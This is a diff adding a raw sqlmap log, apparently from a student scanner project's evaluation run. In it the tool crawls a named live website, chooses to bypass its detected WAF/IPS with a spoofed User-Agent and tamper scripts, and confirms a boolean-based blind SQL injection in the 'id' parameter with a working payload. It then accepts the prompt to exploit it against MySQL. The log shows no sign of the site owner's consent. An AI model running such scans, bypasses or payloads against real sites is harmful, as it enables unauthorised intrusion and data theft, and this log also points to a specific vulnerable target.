@@ -1,0 +1,270 @@
+        ___
+       __H__
+ ___ ___[']_____ ___ ___  {1.10.12.44#dev}
+|_ -| . ["]     | .'| . |
+|___|_  [,]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 21:10:47 /2026-12-26/
+
+
+[21:10:47] [WARNING] using 'E:\sem 6\Project\ScanIQ_Full_Improved_With_Original_SQLmap\ScanIQ_95pct_Dataset_Evaluation\scan_runs\8e4087996e\sqlmap_output' as the output directory
+do you want to check for the existence of site's sitemap(.xml)? [y/N] N
+
+[21:10:51] [INFO] starting crawler for target URL 'https://www.johnxxiii.co.in/php/gallary.php?id=65'
+
+[21:10:51] [INFO] searching for links with depth 1
+got a 302 redirect to 'https://www.johnxxiii.co.in/php/home.php'. Do you want to follow? [Y/n] Y
+
+[21:10:52] [INFO] searching for links with depth 2
+please enter number of threads [Enter for 1 (current)] 1
+
+[21:10:52] [WARNING] running in a single-thread mode. This could take a while
+
+[21:11:01] [CRITICAL] connection was forcibly closed by the target URL
+
+[21:11:09] [WARNING] potential CAPTCHA protection mechanism detected
+do you want to normalize crawling results? [Y/n] Y
+do you want to store crawling results to a temporary file for further processing with other tools? [y/N] N
+
+[21:11:10] [INFO] found a total of 3 targets
+[1/3] URL:
+GET https://www.johnxxiii.co.in/php/gallary.php?id=65
+do you want to test this URL? [Y/n/q]
+> Y
+
+[21:11:10] [INFO] testing URL 'https://www.johnxxiii.co.in/php/gallary.php?id=65'
+
+[21:11:10] [INFO] using 'E:\sem 6\Project\ScanIQ_Full_Improved_With_Original_SQLmap\ScanIQ_95pct_Dataset_Evaluation\scan_runs\8e4087996e\sqlmap_output\results-12262026_0911pm.csv' as the CSV results file in multiple targets mode
+
+[21:11:10] [INFO] testing connection to the target URL
+you have not declared cookie(s), while server wants to set its own ('request_id=f1e11d86-55...8ad8df162b'). Do you want to use those? [Y/n] Y
+
+[21:11:11] [INFO] checking if the target is protected by some kind of WAF/IPS
+
+[21:11:11] [CRITICAL] heuristics detected that the target is protected by some kind of WAF/IPS
+are you sure that you want to continue with further target testing? [Y/n] Y
+do you want sqlmap to try to automatically bypass the WAF/IPS during the run (e.g. by using a non-scanner User-Agent and tamper script(s))? [Y/n] Y
+
+[21:11:11] [INFO] using a random (non-scanner) User-Agent and browser-like headers to bypass the WAF/IPS
+
+[21:11:11] [INFO] testing if the target URL content is stable
+
+[21:11:11] [INFO] target URL content is stable
+
+[21:11:11] [INFO] testing if GET parameter 'id' is dynamic
+
+[21:11:12] [INFO] GET parameter 'id' appears to be dynamic
+
+[21:11:12] [INFO] heuristic (basic) test shows that GET parameter 'id' might be SQL injectable (possible DBMS: 'MySQL')
+
+[21:11:12] [INFO] testing for SQL injection on GET parameter 'id'
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+for the remaining tests, do you want to include all tests for 'MySQL' extending provided level (2) and risk (1) values? [Y/n] Y
+
+[21:11:12] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+
+[21:11:15] [INFO] GET parameter 'id' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable (with --string="2025")
+
+[21:11:15] [INFO] testing 'Generic inline queries'
+
+[21:11:15] [INFO] testing 'MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)'
+
+[21:11:15] [INFO] testing 'MySQL >= 5.6 OR error-based - WHERE or HAVING clause (GTID_SUBSET)'
+
+[21:11:16] [INFO] testing 'MySQL >= 8.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UUID_TO_BIN)'
+
+[21:11:16] [INFO] testing 'MySQL >= 8.0 OR error-based - WHERE or HAVING clause (UUID_TO_BIN)'
+
+[21:11:16] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+
+[21:11:16] [INFO] testing 'MySQL >= 5.1 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+
+[21:11:17] [INFO] testing 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (BIGINT UNSIGNED)'
+
+[21:11:17] [INFO] testing 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (BIGINT UNSIGNED)'
+
+[21:11:17] [INFO] testing 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXP)'
+
+[21:11:17] [INFO] testing 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (EXP)'
+
+[21:11:18] [INFO] testing 'MySQL >= 5.7.8 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON_KEYS)'
+
+[21:11:18] [INFO] testing 'MySQL >= 5.7.8 OR error-based - WHERE or HAVING clause (JSON_KEYS)'
+
+[21:11:18] [INFO] testing 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+
+[21:11:18] [INFO] testing 'MySQL >= 5.0 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+
+[21:11:19] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)'
+
+[21:11:19] [INFO] testing 'MySQL >= 5.1 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)'
+
+[21:11:19] [INFO] testing 'MySQL >= 4.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+
+[21:11:20] [INFO] testing 'MySQL >= 4.1 OR error-based - WHERE or HAVING clause (FLOOR)'
+
+[21:11:20] [INFO] testing 'MySQL OR error-based - WHERE or HAVING clause (FLOOR)'
+
+[21:11:20] [INFO] testing 'MySQL >= 5.1 error-based - PROCEDURE ANALYSE (EXTRACTVALUE)'
+
+[21:11:21] [INFO] testing 'MySQL >= 5.5 error-based - Parameter replace (BIGINT UNSIGNED)'
+
+[21:11:21] [INFO] testing 'MySQL >= 5.5 error-based - Parameter replace (EXP)'
+
+[21:11:21] [INFO] testing 'MySQL >= 5.6 error-based - Parameter replace (GTID_SUBSET)'
+
+[21:11:21] [INFO] testing 'MySQL >= 5.7.8 error-based - Parameter replace (JSON_KEYS)'
+
+[21:11:22] [INFO] testing 'MySQL >= 5.0 error-based - Parameter replace (FLOOR)'
+
+[21:11:22] [INFO] testing 'MySQL >= 5.1 error-based - Parameter replace (UPDATEXML)'
+
+[21:11:22] [INFO] testing 'MySQL >= 5.1 error-based - Parameter replace (EXTRACTVALUE)'
+
+[21:11:23] [INFO] testing 'MySQL inline queries'
+
+[21:11:23] [INFO] testing 'MySQL >= 5.0.12 stacked queries (comment)'
+
+[21:11:23] [INFO] testing 'MySQL >= 5.0.12 stacked queries'
+
+[21:11:23] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP - comment)'
+
+[21:11:24] [INFO] testing 'MySQL >= 5.0.12 stacked queries (query SLEEP)'
+
+[21:11:24] [INFO] testing 'MySQL < 5.0.12 stacked queries (BENCHMARK - comment)'
+
+[21:11:24] [INFO] testing 'MySQL < 5.0.12 stacked queries (BENCHMARK)'
+
+[21:11:24] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP)'
+
+[21:11:25] [INFO] testing 'MySQL >= 5.0.12 OR time-based blind (query SLEEP)'
+
+[21:11:25] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (SLEEP)'
+
+[21:11:25] [INFO] testing 'MySQL >= 5.0.12 OR time-based blind (SLEEP)'
+
+[21:11:25] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (SLEEP - comment)'
+
+[21:11:26] [INFO] testing 'MySQL >= 5.0.12 OR time-based blind (SLEEP - comment)'
+
+[21:11:26] [INFO] testing 'MySQL >= 5.0.12 AND time-based blind (query SLEEP - comment)'
+
+[21:11:26] [INFO] testing 'MySQL >= 5.0.12 OR time-based blind (query SLEEP - comment)'
+
+[21:11:26] [INFO] testing 'MySQL < 5.0.12 AND time-based blind (BENCHMARK)'
+
+[21:11:27] [INFO] testing 'MySQL > 5.0.12 AND time-based blind (heavy query)'
+
+[21:11:27] [INFO] testing 'MySQL < 5.0.12 OR time-based blind (BENCHMARK)'
+
+[21:11:27] [INFO] testing 'MySQL > 5.0.12 OR time-based blind (heavy query)'
+
+[21:11:27] [INFO] testing 'MySQL < 5.0.12 AND time-based blind (BENCHMARK - comment)'
+
+[21:11:28] [INFO] testing 'MySQL > 5.0.12 AND time-based blind (heavy query - comment)'
+
+[21:11:28] [INFO] testing 'MySQL < 5.0.12 OR time-based blind (BENCHMARK - comment)'
+
+[21:11:28] [INFO] testing 'MySQL > 5.0.12 OR time-based blind (heavy query - comment)'
+
+[21:11:28] [INFO] testing 'MySQL >= 5.0.12 RLIKE time-based blind'
+
+[21:11:29] [INFO] testing 'MySQL >= 5.0.12 RLIKE time-based blind (comment)'
+
+[21:11:29] [INFO] testing 'MySQL >= 5.0.12 RLIKE time-based blind (query SLEEP)'
+
+[21:11:29] [INFO] testing 'MySQL >= 5.0.12 RLIKE time-based blind (query SLEEP - comment)'
+
+[21:11:29] [INFO] testing 'MySQL AND time-based blind (ELT)'
+
+[21:11:30] [INFO] testing 'MySQL OR time-based blind (ELT)'
+
+[21:11:30] [INFO] testing 'MySQL AND time-based blind (ELT - comment)'
+
+[21:11:30] [INFO] testing 'MySQL OR time-based blind (ELT - comment)'
+
+[21:11:30] [INFO] testing 'MySQL >= 5.1 time-based blind (heavy query) - PROCEDURE ANALYSE (EXTRACTVALUE)'
+
+[21:11:31] [INFO] testing 'MySQL >= 5.1 time-based blind (heavy query - comment) - PROCEDURE ANALYSE (EXTRACTVALUE)'
+
+[21:11:31] [INFO] testing 'MySQL >= 5.0.12 time-based blind - Parameter replace'
+
+[21:11:31] [INFO] testing 'MySQL >= 5.0.12 time-based blind - Parameter replace (subtraction)'
+
+[21:11:31] [INFO] testing 'MySQL < 5.0.12 time-based blind - Parameter replace (BENCHMARK)'
+
+[21:11:32] [INFO] testing 'MySQL > 5.0.12 time-based blind - Parameter replace (heavy query - comment)'
+
+[21:11:32] [INFO] testing 'MySQL time-based blind - Parameter replace (bool)'
+
+[21:11:32] [INFO] testing 'MySQL time-based blind - Parameter replace (ELT)'
+
+[21:11:33] [INFO] testing 'MySQL time-based blind - Parameter replace (MAKE_SET)'
+
+[21:11:33] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+
+[21:11:33] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+
+[21:11:33] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+
+[21:11:35] [INFO] target URL appears to have 13 columns in query
+injection not exploitable with NULL values. Do you want to try with a random integer value for option '--union-char'? [Y/n] Y
+
+[21:12:02] [WARNING] if UNION based SQL injection is not detected, please consider forcing the back-end DBMS (e.g. '--dbms=mysql')
+
+[21:12:07] [INFO] testing 'Generic UNION query (NULL) - 21 to 40 columns'
+
+[21:12:12] [INFO] testing 'MySQL UNION query (NULL) - 1 to 20 columns'
+
+[21:12:17] [INFO] testing 'MySQL UNION query (random number) - 1 to 20 columns'
+
+[21:12:22] [INFO] testing 'MySQL UNION query (NULL) - 21 to 40 columns'
+
+[21:12:27] [INFO] testing 'MySQL UNION query (random number) - 21 to 40 columns'
+
+[21:12:32] [INFO] testing 'MySQL UNION query (NULL) - 41 to 60 columns'
+
+[21:12:38] [INFO] testing 'MySQL UNION query (random number) - 41 to 60 columns'
+
+[21:12:43] [INFO] testing 'MySQL UNION query (NULL) - 61 to 80 columns'
+
+[21:12:48] [INFO] testing 'MySQL UNION query (random number) - 61 to 80 columns'
+
+[21:12:53] [INFO] testing 'MySQL UNION query (NULL) - 81 to 100 columns'
+
+[21:12:58] [INFO] testing 'MySQL UNION query (random number) - 81 to 100 columns'
+
+[21:13:04] [INFO] checking if the injection point on GET parameter 'id' is a false positive
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 440 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: id=65 AND 9178=9178
+---
+do you want to exploit this SQL injection? [Y/n] Y
+
+[21:13:08] [INFO] testing MySQL
+
+[21:13:08] [INFO] confirming MySQL
+
+[21:13:09] [INFO] the back-end DBMS is MySQL
+
+[21:13:09] [INFO] using tamper scripts 'blindbinary' and 'infoschema2innodb' so data retrieval and table enumeration can pass the WAF/IPS
+back-end DBMS: MySQL >= 5.0.0
+
+[21:13:11] [WARNING] HTTP error codes detected during run:
+406 (Not Acceptable) - 396 times
+SQL injection vulnerability has already been detected against 'www.johnxxiii.co.in'. Do you want to skip further tests involving it? [Y/n] Y
+
+[21:13:11] [INFO] skipping 'https://www.johnxxiii.co.in/embed/?moog_width='
+
+[21:13:11] [INFO] skipping 'https://www.johnxxiii.co.in/php/classannouncements.php?id=1'
+
+[21:13:11] [INFO] you can find results of scanning in multiple targets mode inside the CSV file 'E:\sem 6\Project\ScanIQ_Full_Improved_With_Original_SQLmap\ScanIQ_95pct_Dataset_Evaluation\scan_runs\8e4087996e\sqlmap_output\results-12262026_0911pm.csv'
+
+[*] ending @ 21:13:11 /2026-12-26/
